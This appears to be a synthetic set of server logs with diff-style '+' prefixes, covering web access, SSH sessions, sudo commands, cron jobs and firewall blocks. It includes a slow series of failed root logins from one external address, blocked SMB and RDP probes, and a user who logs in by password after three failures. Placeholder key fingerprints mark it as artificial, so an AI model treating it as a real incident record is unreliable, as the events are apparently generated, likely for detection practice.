+10.20.4.79 - - [23/Dec/2026:07:00:26 +0530] "GET /api/v2/orders?page=2 HTTP/1.1" 404 6608 "-" "Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) Safari/605.1.15"
+Dec 23 07:01:18 db01 sshd[22739]: pam_unix(sshd:session): session closed for user pnair
+Dec 23 07:02:17 app02 sshd[21426]: Accepted publickey for deploy from 10.20.9.18 port 49406 ssh2: ED25519 SHA256:dummy7965
+Dec 23 07:02:18 app02 sshd[21426]: pam_unix(sshd:session): session opened for user deploy(uid=1010) by (uid=0)
+10.20.3.138 - - [23/Dec/2026:07:02:42 +0530] "GET / HTTP/1.1" 401 14519 "-" "Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) Safari/605.1.15"
+10.20.3.90 - - [23/Dec/2026:07:03:45 +0530] "GET /reports/monthly HTTP/1.1" 401 13964 "-" "Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) Safari/605.1.15"
+Dec 23 07:05:00 db01 sshd[12855]: Failed password for root from 198.51.100.140 port 33005 ssh2
+10.20.0.5 - - [23/Dec/2026:07:05:03 +0530] "GET /healthz HTTP/1.1" 200 9291 "-" "Prometheus/2.53.0"
+10.20.2.161 - - [23/Dec/2026:07:06:38 +0530] "GET /dashboard HTTP/1.1" 304 15952 "-" "Mozilla/5.0 (X11; Linux x86_64) Firefox/128.0"
+10.20.0.5 - - [23/Dec/2026:07:10:03 +0530] "GET /healthz HTTP/1.1" 200 15976 "-" "Prometheus/2.53.0"
+Dec 23 07:11:10 web01 sshd[12935]: Accepted publickey for deploy from 10.20.9.30 port 51987 ssh2: ED25519 SHA256:dummy3749
+Dec 23 07:11:11 web01 sshd[12935]: pam_unix(sshd:session): session opened for user deploy(uid=1010) by (uid=0)
+10.20.2.67 - - [23/Dec/2026:07:14:29 +0530] "GET /dashboard HTTP/1.1" 200 3900 "-" "Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) Safari/605.1.15"
+10.20.0.5 - - [23/Dec/2026:07:15:03 +0530] "GET /healthz HTTP/1.1" 200 19993 "-" "Prometheus/2.53.0"
+10.20.4.165 - - [23/Dec/2026:07:15:24 +0530] "GET /dashboard HTTP/1.1" 401 14807 "-" "Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) Safari/605.1.15"
+Dec 23 07:17:01 web01 CRON[967]: (root) CMD (cd / && run-parts --report /etc/cron.hourly)
+Dec 23 07:17:01 app02 CRON[30121]: (root) CMD (cd / && run-parts --report /etc/cron.hourly)
+Dec 23 07:17:01 db01 CRON[5730]: (root) CMD (cd / && run-parts --report /etc/cron.hourly)
+Dec 23 07:17:01 bastion01 CRON[20578]: (root) CMD (cd / && run-parts --report /etc/cron.hourly)
+10.20.3.127 - - [23/Dec/2026:07:19:53 +0530] "GET /api/v2/inventory?sku=AX-4471 HTTP/1.1" 200 19447 "-" "Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) Safari/605.1.15"
+10.20.0.5 - - [23/Dec/2026:07:20:03 +0530] "GET /healthz HTTP/1.1" 200 2148 "-" "Prometheus/2.53.0"
+10.20.2.12 - - [23/Dec/2026:07:21:59 +0530] "POST /api/v2/session HTTP/1.1" 200 3829 "-" "Mozilla/5.0 (X11; Linux x86_64) Firefox/128.0"
+10.20.0.5 - - [23/Dec/2026:07:25:03 +0530] "GET /healthz HTTP/1.1" 200 12924 "-" "Prometheus/2.53.0"
+10.20.4.97 - - [23/Dec/2026:07:27:37 +0530] "GET /dashboard HTTP/1.1" 404 945 "-" "Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) Safari/605.1.15"
+10.20.1.77 - - [23/Dec/2026:07:27:41 +0530] "GET / HTTP/1.1" 401 4755 "-" "Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) Safari/605.1.15"
+Dec 23 07:28:00 db01 sshd[6446]: Failed password for root from 198.51.100.140 port 33006 ssh2
+Dec 23 07:28:17 app02 sshd[21426]: pam_unix(sshd:session): session closed for user deploy
+Dec 23 07:29:22 web01 sudo: pnair : TTY=pts/1 ; PWD=/home/pnair ; USER=root ; COMMAND=/usr/bin/apt update
+Dec 23 07:30:01 bastion01 kernel: [44748.815741] [UFW BLOCK] IN=eth0 OUT= SRC=198.51.100.94 DST=10.20.0.11 PROTO=TCP SPT=51281 DPT=445
+10.20.0.5 - - [23/Dec/2026:07:30:03 +0530] "GET /healthz HTTP/1.1" 200 9979 "-" "Prometheus/2.53.0"
+Dec 23 07:30:03 bastion01 sudo: pnair : TTY=pts/3 ; PWD=/home/pnair ; USER=root ; COMMAND=/usr/bin/systemctl status nginx
+Dec 23 07:30:10 web01 sshd[12935]: pam_unix(sshd:session): session closed for user deploy
+Dec 23 07:30:48 web01 sudo: pnair : TTY=pts/3 ; PWD=/home/pnair ; USER=root ; COMMAND=/usr/bin/tail -n 100 /var/log/syslog
+10.20.3.221 - - [23/Dec/2026:07:32:20 +0530] "GET /api/v2/inventory?sku=AX-4471 HTTP/1.1" 200 17015 "-" "Mozilla/5.0 (X11; Linux x86_64) Firefox/128.0"
+10.20.0.5 - - [23/Dec/2026:07:35:03 +0530] "GET /healthz HTTP/1.1" 200 18082 "-" "Prometheus/2.53.0"
+10.20.3.183 - - [23/Dec/2026:07:35:16 +0530] "GET /api/v2/inventory?sku=AX-4471 HTTP/1.1" 200 15469 "-" "Mozilla/5.0 (X11; Linux x86_64) Firefox/128.0"
+Dec 23 07:35:58 bastion01 sshd[5845]: Accepted publickey for akumar from 10.20.9.15 port 41371 ssh2: ED25519 SHA256:dummy4004
+Dec 23 07:35:59 bastion01 sshd[5845]: pam_unix(sshd:session): session opened for user akumar(uid=1002) by (uid=0)
+Dec 23 07:36:55 db01 kernel: [84592.719232] [UFW BLOCK] IN=eth0 OUT= SRC=198.51.100.187 DST=10.20.0.11 PROTO=TCP SPT=49420 DPT=3389
+10.20.0.5 - - [23/Dec/2026:07:40:03 +0530] "GET /healthz HTTP/1.1" 200 5061 "-" "Prometheus/2.53.0"
+Dec 23 07:44:58 bastion01 sshd[5845]: pam_unix(sshd:session): session closed for user akumar
+10.20.0.5 - - [23/Dec/2026:07:45:03 +0530] "GET /healthz HTTP/1.1" 200 4578 "-" "Prometheus/2.53.0"
+10.20.2.170 - - [23/Dec/2026:07:47:08 +0530] "GET /assets/main.css HTTP/1.1" 200 12314 "-" "Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) Safari/605.1.15"
+10.20.4.136 - - [23/Dec/2026:07:47:36 +0530] "POST /api/v2/session HTTP/1.1" 200 8628 "-" "Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) Safari/605.1.15"
+10.20.0.5 - - [23/Dec/2026:07:50:03 +0530] "GET /healthz HTTP/1.1" 200 14386 "-" "Prometheus/2.53.0"
+Dec 23 07:50:39 web01 kernel: [99384.995389] [UFW BLOCK] IN=eth0 OUT= SRC=198.51.100.96 DST=10.20.0.11 PROTO=TCP SPT=56095 DPT=445
+Dec 23 07:51:00 db01 sshd[14908]: Failed password for root from 198.51.100.140 port 33007 ssh2
+10.20.3.189 - - [23/Dec/2026:07:51:26 +0530] "GET /api/v2/orders?page=2 HTTP/1.1" 200 7193 "-" "Mozilla/5.0 (X11; Linux x86_64) Firefox/128.0"
+10.20.1.183 - - [23/Dec/2026:07:52:03 +0530] "GET /reports/monthly HTTP/1.1" 200 12531 "-" "Mozilla/5.0 (X11; Linux x86_64) Firefox/128.0"
+10.20.2.18 - - [23/Dec/2026:07:53:19 +0530] "POST /api/v2/session HTTP/1.1" 200 11763 "-" "Mozilla/5.0 (X11; Linux x86_64) Firefox/128.0"
+10.20.0.5 - - [23/Dec/2026:07:55:03 +0530] "GET /healthz HTTP/1.1" 200 1441 "-" "Prometheus/2.53.0"
+10.20.3.127 - - [23/Dec/2026:07:55:35 +0530] "GET /api/v2/orders?page=2 HTTP/1.1" 200 15663 "-" "Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) Safari/605.1.15"
+10.20.2.185 - - [23/Dec/2026:07:58:04 +0530] "POST /api/v2/session HTTP/1.1" 200 3786 "-" "Mozilla/5.0 (X11; Linux x86_64) Firefox/128.0"
+10.20.1.198 - - [23/Dec/2026:07:59:59 +0530] "GET / HTTP/1.1" 201 12539 "-" "Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) Safari/605.1.15"
+10.20.0.5 - - [23/Dec/2026:08:00:03 +0530] "GET /healthz HTTP/1.1" 200 12009 "-" "Prometheus/2.53.0"
+10.20.4.148 - - [23/Dec/2026:08:04:13 +0530] "GET /reports/monthly HTTP/1.1" 201 1307 "-" "Mozilla/5.0 (X11; Linux x86_64) Firefox/128.0"
+10.20.0.5 - - [23/Dec/2026:08:05:03 +0530] "GET /healthz HTTP/1.1" 200 3092 "-" "Prometheus/2.53.0"
+10.20.1.25 - - [23/Dec/2026:08:05:46 +0530] "GET /assets/main.css HTTP/1.1" 304 5602 "-" "Mozilla/5.0 (X11; Linux x86_64) Firefox/128.0"
+10.20.2.85 - - [23/Dec/2026:08:08:28 +0530] "POST /api/v2/session HTTP/1.1" 401 173 "-" "Mozilla/5.0 (X11; Linux x86_64) Firefox/128.0"
+10.20.3.47 - - [23/Dec/2026:08:09:57 +0530] "GET /api/v2/inventory?sku=AX-4471 HTTP/1.1" 200 9194 "-" "Mozilla/5.0 (X11; Linux x86_64) Firefox/128.0"
+10.20.0.5 - - [23/Dec/2026:08:10:03 +0530] "GET /healthz HTTP/1.1" 200 9882 "-" "Prometheus/2.53.0"
+10.20.3.134 - - [23/Dec/2026:08:10:54 +0530] "GET /dashboard HTTP/1.1" 304 12723 "-" "Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) Safari/605.1.15"
+Dec 23 08:14:00 db01 sshd[9937]: Failed password for root from 198.51.100.140 port 33008 ssh2
+10.20.0.5 - - [23/Dec/2026:08:15:03 +0530] "GET /healthz HTTP/1.1" 200 397 "-" "Prometheus/2.53.0"
+10.20.4.77 - - [23/Dec/2026:08:15:36 +0530] "GET /assets/main.css HTTP/1.1" 401 12294 "-" "Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) Safari/605.1.15"
+Dec 23 08:17:01 web01 CRON[16288]: (root) CMD (cd / && run-parts --report /etc/cron.hourly)
+Dec 23 08:17:01 app02 CRON[17250]: (root) CMD (cd / && run-parts --report /etc/cron.hourly)
+Dec 23 08:17:01 db01 CRON[15075]: (root) CMD (cd / && run-parts --report /etc/cron.hourly)
+Dec 23 08:17:01 bastion01 CRON[31497]: (root) CMD (cd / && run-parts --report /etc/cron.hourly)
+10.20.4.236 - - [23/Dec/2026:08:19:35 +0530] "GET /reports/monthly HTTP/1.1" 200 12325 "-" "Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) Safari/605.1.15"
+10.20.0.5 - - [23/Dec/2026:08:20:03 +0530] "GET /healthz HTTP/1.1" 200 1117 "-" "Prometheus/2.53.0"
+10.20.4.133 - - [23/Dec/2026:08:21:26 +0530] "GET /dashboard HTTP/1.1" 201 10609 "-" "Mozilla/5.0 (X11; Linux x86_64) Firefox/128.0"
+10.20.2.234 - - [23/Dec/2026:08:22:42 +0530] "POST /api/v2/session HTTP/1.1" 200 13066 "-" "Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) Safari/605.1.15"
+10.20.0.5 - - [23/Dec/2026:08:25:03 +0530] "GET /healthz HTTP/1.1" 200 1292 "-" "Prometheus/2.53.0"
+10.20.0.5 - - [23/Dec/2026:08:30:03 +0530] "GET /healthz HTTP/1.1" 200 17458 "-" "Prometheus/2.53.0"
+10.20.1.33 - - [23/Dec/2026:08:30:50 +0530] "GET /api/v2/inventory?sku=AX-4471 HTTP/1.1" 200 17792 "-" "Mozilla/5.0 (X11; Linux x86_64) Firefox/128.0"
+Dec 23 08:34:26 app02 sshd[4470]: Accepted publickey for rmehta from 10.20.9.37 port 45735 ssh2: ED25519 SHA256:dummy2174
+Dec 23 08:34:27 app02 sshd[4470]: pam_unix(sshd:session): session opened for user rmehta(uid=1001) by (uid=0)
+10.20.0.5 - - [23/Dec/2026:08:35:03 +0530] "GET /healthz HTTP/1.1" 200 4166 "-" "Prometheus/2.53.0"
+Dec 23 08:37:00 db01 sshd[2369]: Failed password for root from 198.51.100.140 port 33009 ssh2
+10.20.4.205 - - [23/Dec/2026:08:37:31 +0530] "GET /dashboard HTTP/1.1" 201 14809 "-" "Mozilla/5.0 (X11; Linux x86_64) Firefox/128.0"
+10.20.0.5 - - [23/Dec/2026:08:40:03 +0530] "GET /healthz HTTP/1.1" 200 5609 "-" "Prometheus/2.53.0"
+10.20.3.228 - - [23/Dec/2026:08:44:31 +0530] "GET /assets/main.css HTTP/1.1" 200 16098 "-" "Mozilla/5.0 (X11; Linux x86_64) Firefox/128.0"
+10.20.0.5 - - [23/Dec/2026:08:45:03 +0530] "GET /healthz HTTP/1.1" 200 13388 "-" "Prometheus/2.53.0"
+10.20.1.137 - - [23/Dec/2026:08:48:07 +0530] "GET /dashboard HTTP/1.1" 404 5432 "-" "Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) Safari/605.1.15"
+Dec 23 08:49:26 app02 sshd[4470]: pam_unix(sshd:session): session closed for user rmehta
+10.20.0.5 - - [23/Dec/2026:08:50:03 +0530] "GET /healthz HTTP/1.1" 200 7100 "-" "Prometheus/2.53.0"
+10.20.0.5 - - [23/Dec/2026:08:55:03 +0530] "GET /healthz HTTP/1.1" 200 4483 "-" "Prometheus/2.53.0"
+10.20.4.113 - - [23/Dec/2026:08:56:45 +0530] "GET /docs/etc/passwd-policy HTTP/1.1" 200 3500 "-" "Mozilla/5.0 (X11; Linux x86_64) Firefox/128.0"
+Dec 23 08:57:26 app02 sudo: pnair : TTY=pts/2 ; PWD=/home/pnair ; USER=root ; COMMAND=/usr/bin/journalctl -u app --since today
+10.20.4.54 - - [23/Dec/2026:08:59:03 +0530] "GET /api/v2/orders?page=2 HTTP/1.1" 401 17955 "-" "Mozilla/5.0 (X11; Linux x86_64) Firefox/128.0"
+Dec 23 09:00:00 db01 sshd[12664]: Failed password for root from 198.51.100.140 port 33010 ssh2
+10.20.0.5 - - [23/Dec/2026:09:00:03 +0530] "GET /healthz HTTP/1.1" 200 668 "-" "Prometheus/2.53.0"
+10.20.2.186 - - [23/Dec/2026:09:00:26 +0530] "POST /api/v2/session HTTP/1.1" 200 18179 "-" "Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) Safari/605.1.15"
+10.20.1.59 - - [23/Dec/2026:09:01:53 +0530] "GET /dashboard HTTP/1.1" 201 7799 "-" "Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) Safari/605.1.15"
+10.20.1.106 - - [23/Dec/2026:09:02:11 +0530] "GET /assets/main.css HTTP/1.1" 404 14729 "-" "Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) Safari/605.1.15"
+Dec 23 09:02:23 web01 sshd[28347]: Accepted publickey for rmehta from 10.20.9.29 port 53476 ssh2: ED25519 SHA256:dummy6543
+Dec 23 09:02:24 web01 sshd[28347]: pam_unix(sshd:session): session opened for user rmehta(uid=1001) by (uid=0)
+10.20.0.5 - - [23/Dec/2026:09:05:03 +0530] "GET /healthz HTTP/1.1" 200 546 "-" "Prometheus/2.53.0"
+10.20.0.5 - - [23/Dec/2026:09:10:03 +0530] "GET /healthz HTTP/1.1" 200 16184 "-" "Prometheus/2.53.0"
+Dec 23 09:10:23 web01 sshd[28347]: pam_unix(sshd:session): session closed for user rmehta
+10.20.2.221 - - [23/Dec/2026:09:11:16 +0530] "GET / HTTP/1.1" 401 8068 "-" "Mozilla/5.0 (X11; Linux x86_64) Firefox/128.0"
+10.20.0.5 - - [23/Dec/2026:09:15:03 +0530] "GET /healthz HTTP/1.1" 200 2588 "-" "Prometheus/2.53.0"
+Dec 23 09:16:32 db01 sshd[8543]: Accepted publickey for pnair from 10.20.9.19 port 49326 ssh2: ED25519 SHA256:dummy1263
+Dec 23 09:16:33 db01 sshd[8543]: pam_unix(sshd:session): session opened for user pnair(uid=1003) by (uid=0)
+Dec 23 09:17:01 web01 CRON[5027]: (root) CMD (cd / && run-parts --report /etc/cron.hourly)
+Dec 23 09:17:01 app02 CRON[17221]: (root) CMD (cd / && run-parts --report /etc/cron.hourly)
+Dec 23 09:17:01 db01 CRON[12801]: (root) CMD (cd / && run-parts --report /etc/cron.hourly)
+Dec 23 09:17:01 bastion01 CRON[19519]: (root) CMD (cd / && run-parts --report /etc/cron.hourly)
+10.20.2.158 - - [23/Dec/2026:09:17:54 +0530] "GET /reports/monthly HTTP/1.1" 200 19898 "-" "Mozilla/5.0 (X11; Linux x86_64) Firefox/128.0"
+Dec 23 09:18:32 db01 sshd[8543]: pam_unix(sshd:session): session closed for user pnair
+10.20.3.221 - - [23/Dec/2026:09:19:40 +0530] "POST /api/v2/session HTTP/1.1" 304 16158 "-" "Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) Safari/605.1.15"
+10.20.0.5 - - [23/Dec/2026:09:20:03 +0530] "GET /healthz HTTP/1.1" 200 958 "-" "Prometheus/2.53.0"
+10.20.4.73 - - [23/Dec/2026:09:22:04 +0530] "GET / HTTP/1.1" 404 11677 "-" "Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) Safari/605.1.15"
+Dec 23 09:23:00 db01 sshd[15687]: Failed password for root from 198.51.100.140 port 33011 ssh2
+10.20.1.132 - - [23/Dec/2026:09:23:22 +0530] "GET /reports/monthly HTTP/1.1" 201 9987 "-" "Mozilla/5.0 (X11; Linux x86_64) Firefox/128.0"
+10.20.0.5 - - [23/Dec/2026:09:25:03 +0530] "GET /healthz HTTP/1.1" 200 9143 "-" "Prometheus/2.53.0"
+10.20.0.5 - - [23/Dec/2026:09:30:03 +0530] "GET /healthz HTTP/1.1" 200 16808 "-" "Prometheus/2.53.0"
+Dec 23 09:32:53 bastion01 sudo: pnair : TTY=pts/0 ; PWD=/home/pnair ; USER=root ; COMMAND=/usr/bin/apt update
+10.20.3.167 - - [23/Dec/2026:09:33:14 +0530] "GET /api/v2/inventory?sku=AX-4471 HTTP/1.1" 401 16414 "-" "Mozilla/5.0 (X11; Linux x86_64) Firefox/128.0"
+10.20.4.177 - - [23/Dec/2026:09:34:57 +0530] "GET /api/v2/inventory?sku=AX-4471 HTTP/1.1" 200 14450 "-" "Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) Safari/605.1.15"
+10.20.0.5 - - [23/Dec/2026:09:35:03 +0530] "GET /healthz HTTP/1.1" 200 8077 "-" "Prometheus/2.53.0"
+10.20.3.171 - - [23/Dec/2026:09:37:10 +0530] "POST /api/v2/session HTTP/1.1" 200 19210 "-" "Mozilla/5.0 (X11; Linux x86_64) Firefox/128.0"
+10.20.4.229 - - [23/Dec/2026:09:37:50 +0530] "GET /assets/main.css HTTP/1.1" 401 561 "-" "Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) Safari/605.1.15"
+10.20.4.186 - - [23/Dec/2026:09:38:10 +0530] "GET /api/v2/inventory?sku=AX-4471 HTTP/1.1" 200 11710 "-" "Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) Safari/605.1.15"
+10.20.0.5 - - [23/Dec/2026:09:40:03 +0530] "GET /healthz HTTP/1.1" 200 3160 "-" "Prometheus/2.53.0"
+10.20.2.204 - - [23/Dec/2026:09:42:09 +0530] "GET /assets/main.css HTTP/1.1" 200 2161 "-" "Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) Safari/605.1.15"
+Dec 23 09:42:33 bastion01 sshd[19199]: Accepted publickey for deploy from 10.20.9.22 port 54344 ssh2: ED25519 SHA256:dummy9599
+Dec 23 09:42:34 bastion01 sshd[19199]: pam_unix(sshd:session): session opened for user deploy(uid=1010) by (uid=0)
+10.20.1.195 - - [23/Dec/2026:09:43:50 +0530] "GET /assets/main.css HTTP/1.1" 200 16724 "-" "Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) Safari/605.1.15"
+Dec 23 09:44:33 bastion01 sshd[19199]: pam_unix(sshd:session): session closed for user deploy
+10.20.0.5 - - [23/Dec/2026:09:45:03 +0530] "GET /healthz HTTP/1.1" 200 4082 "-" "Prometheus/2.53.0"
+Dec 23 09:46:00 db01 sshd[2742]: Failed password for root from 198.51.100.140 port 33012 ssh2
+10.20.3.96 - - [23/Dec/2026:09:47:15 +0530] "GET / HTTP/1.1" 404 9913 "-" "Mozilla/5.0 (X11; Linux x86_64) Firefox/128.0"
+Dec 23 09:48:05 db01 sshd[28569]: Accepted publickey for rmehta from 10.20.9.37 port 50865 ssh2: ED25519 SHA256:dummy5450
+Dec 23 09:48:06 db01 sshd[28569]: pam_unix(sshd:session): session opened for user rmehta(uid=1001) by (uid=0)
+10.20.0.5 - - [23/Dec/2026:09:50:03 +0530] "GET /healthz HTTP/1.1" 200 16218 "-" "Prometheus/2.53.0"
+10.20.2.148 - - [23/Dec/2026:09:51:22 +0530] "GET /dashboard HTTP/1.1" 200 19499 "-" "Mozilla/5.0 (X11; Linux x86_64) Firefox/128.0"
+10.20.2.15 - - [23/Dec/2026:09:52:57 +0530] "GET /reports/monthly HTTP/1.1" 200 13348 "-" "Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) Safari/605.1.15"
+10.20.3.135 - - [23/Dec/2026:09:54:40 +0530] "GET / HTTP/1.1" 304 2249 "-" "Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) Safari/605.1.15"
+10.20.0.5 - - [23/Dec/2026:09:55:03 +0530] "GET /healthz HTTP/1.1" 200 3318 "-" "Prometheus/2.53.0"
+10.20.4.198 - - [23/Dec/2026:09:55:07 +0530] "GET /dashboard HTTP/1.1" 200 2272 "-" "Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) Safari/605.1.15"
+Dec 23 09:56:52 bastion01 kernel: [51114.131838] [UFW BLOCK] IN=eth0 OUT= SRC=198.51.100.145 DST=10.20.0.11 PROTO=TCP SPT=45165 DPT=3389
+10.20.3.115 - - [23/Dec/2026:09:57:25 +0530] "GET /api/v2/inventory?sku=AX-4471 HTTP/1.1" 304 10874 "-" "Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) Safari/605.1.15"
+10.20.0.5 - - [23/Dec/2026:10:00:03 +0530] "GET /healthz HTTP/1.1" 200 8340 "-" "Prometheus/2.53.0"
+Dec 23 10:04:00 bastion01 sshd[15883]: Failed password for akumar from 10.20.9.22 port 50210 ssh2
+Dec 23 10:04:09 bastion01 sshd[16208]: Failed password for akumar from 10.20.9.22 port 50211 ssh2
+Dec 23 10:04:18 bastion01 sshd[22947]: Failed password for akumar from 10.20.9.22 port 50212 ssh2
+Dec 23 10:04:40 bastion01 sshd[26959]: Accepted password for akumar from 10.20.9.22 port 50214 ssh2
+10.20.0.5 - - [23/Dec/2026:10:05:03 +0530] "GET /healthz HTTP/1.1" 200 5685 "-" "Prometheus/2.53.0"
+10.20.2.218 - - [23/Dec/2026:10:05:36 +0530] "GET / HTTP/1.1" 200 11597 "-" "Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) Safari/605.1.15"
+10.20.4.56 - - [23/Dec/2026:10:05:53 +0530] "GET / HTTP/1.1" 200 18971 "-" "Mozilla/5.0 (X11; Linux x86_64) Firefox/128.0"
+Dec 23 10:08:35 app02 kernel: [77720.501714] [UFW BLOCK] IN=eth0 OUT= SRC=198.51.100.14 DST=10.20.0.11 PROTO=TCP SPT=40889 DPT=3389
+Dec 23 10:09:00 db01 sshd[2621]: Failed password for root from 198.51.100.140 port 33013 ssh2
+10.20.4.117 - - [23/Dec/2026:10:09:03 +0530] "GET /api/v2/inventory?sku=AX-4471 HTTP/1.1" 200 11166 "-" "Mozilla/5.0 (X11; Linux x86_64) Firefox/128.0"
+10.20.0.5 - - [23/Dec/2026:10:10:03 +0530] "GET /healthz HTTP/1.1" 200 3639 "-" "Prometheus/2.53.0"
+10.20.3.80 - - [23/Dec/2026:10:11:59 +0530] "GET /api/v2/orders?page=2 HTTP/1.1" 404 11036 "-" "Mozilla/5.0 (X11; Linux x86_64) Firefox/128.0"
+10.20.3.47 - - [23/Dec/2026:10:12:40 +0530] "GET /reports/monthly HTTP/1.1" 200 10618 "-" "Mozilla/5.0 (X11; Linux x86_64) Firefox/128.0"
+Dec 23 10:13:05 db01 sshd[28569]: pam_unix(sshd:session): session closed for user rmehta
+Dec 23 10:14:10 app02 sudo: akumar : TTY=pts/2 ; PWD=/home/akumar ; USER=root ; COMMAND=/usr/bin/tail -n 100 /var/log/syslog
+10.20.0.5 - - [23/Dec/2026:10:15:03 +0530] "GET /healthz HTTP/1.1" 200 15294 "-" "Prometheus/2.53.0"
+Dec 23 10:17:01 web01 CRON[6161]: (root) CMD (cd / && run-parts --report /etc/cron.hourly)
+Dec 23 10:17:01 app02 CRON[29607]: (root) CMD (cd / && run-parts --report /etc/cron.hourly)
+Dec 23 10:17:01 db01 CRON[4414]: (root) CMD (cd / && run-parts --report /etc/cron.hourly)
+Dec 23 10:17:01 bastion01 CRON[19635]: (root) CMD (cd / && run-parts --report /etc/cron.hourly)
+10.20.0.5 - - [23/Dec/2026:10:20:03 +0530] "GET /healthz HTTP/1.1" 200 11900 "-" "Prometheus/2.53.0"
+10.20.3.31 - - [23/Dec/2026:10:23:24 +0530] "GET /reports/monthly HTTP/1.1" 200 2062 "-" "Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) Safari/605.1.15"
+10.20.2.101 - - [23/Dec/2026:10:24:15 +0530] "GET /api/v2/inventory?sku=AX-4471 HTTP/1.1" 201 15353 "-" "Mozilla/5.0 (X11; Linux x86_64) Firefox/128.0"
+10.20.0.5 - - [23/Dec/2026:10:25:03 +0530] "GET /healthz HTTP/1.1" 200 19944 "-" "Prometheus/2.53.0"
+10.20.4.94 - - [23/Dec/2026:10:28:23 +0530] "GET /assets/main.css HTTP/1.1" 304 16656 "-" "Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) Safari/605.1.15"
+10.20.0.5 - - [23/Dec/2026:10:30:03 +0530] "GET /healthz HTTP/1.1" 200 13768 "-" "Prometheus/2.53.0"
+Dec 23 10:30:42 app02 sshd[14013]: Accepted publickey for pnair from 10.20.9.37 port 40989 ssh2: ED25519 SHA256:dummy7097
+Dec 23 10:30:43 app02 sshd[14013]: pam_unix(sshd:session): session opened for user pnair(uid=1003) by (uid=0)
+10.20.4.209 - - [23/Dec/2026:10:31:27 +0530] "POST /api/v2/session HTTP/1.1" 200 7922 "-" "Mozilla/5.0 (X11; Linux x86_64) Firefox/128.0"
+10.20.1.114 - - [23/Dec/2026:10:31:40 +0530] "GET / HTTP/1.1" 200 17563 "-" "Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) Safari/605.1.15"
+Dec 23 10:32:00 db01 sshd[13063]: Failed password for root from 198.51.100.140 port 33014 ssh2
+Dec 23 10:33:01 app02 sudo: pnair : TTY=pts/0 ; PWD=/home/pnair ; USER=root ; COMMAND=/usr/bin/journalctl -u app --since today
+10.20.0.5 - - [23/Dec/2026:10:35:03 +0530] "GET /healthz HTTP/1.1" 200 17630 "-" "Prometheus/2.53.0"
+Dec 23 10:37:42 app02 sshd[14013]: pam_unix(sshd:session): session closed for user pnair
+Dec 23 10:38:06 db01 sshd[19079]: Accepted publickey for deploy from 10.20.9.38 port 48964 ssh2: ED25519 SHA256:dummy2922
+Dec 23 10:38:07 db01 sshd[19079]: pam_unix(sshd:session): session opened for user deploy(uid=1010) by (uid=0)
+10.20.0.5 - - [23/Dec/2026:10:40:03 +0530] "GET /healthz HTTP/1.1" 200 19187 "-" "Prometheus/2.53.0"
+Dec 23 10:43:20 bastion01 sudo: rmehta : TTY=pts/3 ; PWD=/home/rmehta ; USER=root ; COMMAND=/usr/bin/journalctl -u app --since today
+10.20.4.92 - - [23/Dec/2026:10:44:13 +0530] "GET /api/v2/inventory?sku=AX-4471 HTTP/1.1" 201 8329 "-" "Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) Safari/605.1.15"
+10.20.0.5 - - [23/Dec/2026:10:45:03 +0530] "GET /healthz HTTP/1.1" 200 5688 "-" "Prometheus/2.53.0"
+10.20.1.29 - - [23/Dec/2026:10:48:03 +0530] "POST /api/v2/session HTTP/1.1" 201 12659 "-" "Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) Safari/605.1.15"
+10.20.3.169 - - [23/Dec/2026:10:49:48 +0530] "GET / HTTP/1.1" 404 2989 "-" "Mozilla/5.0 (X11; Linux x86_64) Firefox/128.0"
+10.20.0.5 - - [23/Dec/2026:10:50:03 +0530] "GET /healthz HTTP/1.1" 200 1010 "-" "Prometheus/2.53.0"
+10.20.4.75 - - [23/Dec/2026:10:54:08 +0530] "GET /api/v2/inventory?sku=AX-4471 HTTP/1.1" 200 15576 "-" "Mozilla/5.0 (X11; Linux x86_64) Firefox/128.0"
+Dec 23 10:55:00 db01 sshd[2373]: Failed password for root from 198.51.100.140 port 33015 ssh2
+10.20.0.5 - - [23/Dec/2026:10:55:03 +0530] "GET /healthz HTTP/1.1" 200 8598 "-" "Prometheus/2.53.0"
+10.20.3.61 - - [23/Dec/2026:10:55:43 +0530] "GET / HTTP/1.1" 404 16802 "-" "Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) Safari/605.1.15"
+Dec 23 10:57:06 db01 sshd[19079]: pam_unix(sshd:session): session closed for user deploy
+10.20.3.27 - - [23/Dec/2026:10:57:53 +0530] "GET /reports/monthly HTTP/1.1" 404 10599 "-" "Mozilla/5.0 (X11; Linux x86_64) Firefox/128.0"
